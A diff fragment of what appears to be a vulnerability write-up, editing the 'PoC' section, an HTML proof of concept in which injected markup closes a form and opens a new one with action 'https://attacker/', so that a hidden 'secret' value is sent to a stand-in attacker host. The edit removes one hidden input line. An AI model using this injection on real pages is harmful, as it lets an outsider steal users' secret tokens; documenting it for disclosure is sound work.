@@ -436,7 +436,6 @@ PoC:
 ```html
 <form action="form">
 <input type="hidden" name="q" value=""></form><form action=https://attacker/">
-<input type="hidden" name="q2" value="">
 <input type="hidden" name="secret" value="a09d3ef0">
 <input type="submit">
 </form>
